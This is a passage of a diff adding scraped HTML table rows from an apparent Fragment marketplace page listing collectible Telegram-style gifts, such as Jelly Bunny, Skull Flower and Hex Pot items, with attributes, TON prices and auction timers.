+<a class="table-cell" href="/gift/evileye-22499?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-07T15:43:59+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/jellybunny-41313?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/jellybunny-41313.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Jelly Bunny #41313</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Dad Joke, Copper, Cherry</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/jellybunny-41313?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">11</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-12T17:43:51+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/jellybunny-41313?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-12T17:43:51+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/skullflower-1614?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/skullflower-1614.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Skull Flower #1614</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Chromium, Pure Gold, Spider Web</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/skullflower-1614?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">150</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-16T20:59:11+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/skullflower-1614?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-16T20:59:11+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/spyagaric-38560?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/spyagaric-38560.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Spy Agaric #38560</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Liquid Metal, Persimmon, Fish Skeleton</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/spyagaric-38560?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">9</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-17T23:54:20+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/spyagaric-38560?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-17T23:54:20+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/hexpot-3233?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/hexpot-3233.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Hex Pot #3233</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Witchy, Roman Silver, Crow</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/hexpot-3233?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">33</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-20T22:43:40+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/hexpot-3233?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-20T22:43:40+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/jesterhat-41851?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/jesterhat-41851.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Jester Hat #41851</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Fancy, Hunter Green, Chili Pepper</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/jesterhat-41851?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">5</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-23T09:52:43+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/jesterhat-41851?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-23T09:52:43+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/homemadecake-100439?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/homemadecake-100439.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Homemade Cake #100439</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Sugar Bows, Onyx Black, Like</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/homemadecake-100439?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">77</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-23T14:31:59+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/homemadecake-100439?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-23T14:31:59+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/jellybunny-6718?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/jellybunny-6718.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Jelly Bunny #6718</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Mummy, Satin Gold, Gem</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/jellybunny-6718?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">10</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-23T15:00:13+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/jellybunny-6718?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-23T15:00:13+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/homemadecake-137402?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/homemadecake-137402.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Homemade Cake #137402</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Rainbow Glow, Hunter Green, Axe</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/homemadecake-137402?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">125</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-24T09:18:16+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/homemadecake-137402?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-24T09:18:16+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/berrybox-3545?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/berrybox-3545.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Berry Box #3545</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Art Project, Copper, Cunning Fox</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/berrybox-3545?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">17</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-25T13:27:43+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/berrybox-3545?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-25T13:27:43+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/spyagaric-38210?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/spyagaric-38210.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Spy Agaric #38210</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Liquid Metal, Sapphire, Burger</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/spyagaric-38210?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">8</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-27T04:09:33+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/spyagaric-38210?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-27T04:09:33+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/skullflower-10415?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/skullflower-10415.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Skull Flower #10415</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Cobweb, Cobalt Blue, Toilet Paper</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/skullflower-10415?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">77</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-28T15:29:55+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/skullflower-10415?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-28T15:29:55+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/lootbag-3032?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/lootbag-3032.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Loot Bag #3032</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Contour, Black, Oculus</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/lootbag-3032?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">2,000</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-01-28T16:43:32+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/lootbag-3032?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-01-28T16:43:32+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/hexpot-47546?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/hexpot-47546.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Hex Pot #47546</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Desert Friend, Moonstone, Cauldron</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/hexpot-47546?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">11</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-02-01T18:53:12+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/hexpot-47546?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-02-01T18:53:12+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/homemadecake-32530?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/homemadecake-32530.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Homemade Cake #32530</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Sand Castle, Aquamarine, Ladybug</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/homemadecake-32530?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">9</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-02-03T10:25:47+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/homemadecake-32530?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-02-03T10:25:47+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/homemadecake-127593?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/homemadecake-127593.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Homemade Cake #127593</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Blue Depth, Onyx Black, Bunny</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/homemadecake-127593?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">90</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-02-06T14:15:12+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/homemadecake-127593?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-02-06T14:15:12+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/skullflower-17328?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/skullflower-17328.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Skull Flower #17328</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Citrus Twist, Rosewood, Potion</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/skullflower-17328?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">18</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-02-07T20:24:41+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/skullflower-17328?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-02-07T20:24:41+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/homemadecake-48588?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/homemadecake-48588.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Homemade Cake #48588</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Valentine, Steel Grey, Spider Web</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/homemadecake-48588?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">17</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-02-10T21:56:47+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/homemadecake-48588?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-02-10T21:56:47+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/homemadecake-75734?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/homemadecake-75734.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Homemade Cake #75734</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Pink Whirl, Roman Silver, Chest</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/homemadecake-75734?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">14</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-02-10T21:57:10+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/homemadecake-75734?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-02-10T21:57:10+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/evileye-925?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/evileye-925.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Evil Eye #925</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Morphing, Onyx Black, Severed Hand</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/evileye-925?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">500</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2026-02-13T06:00:14+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/evileye-925?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2026-02-13T06:00:14+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/trappedheart-630?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/trappedheart-630.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Trapped Heart #630</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Goldie, Light Olive, Seahorse</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/trappedheart-630?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">500</div>
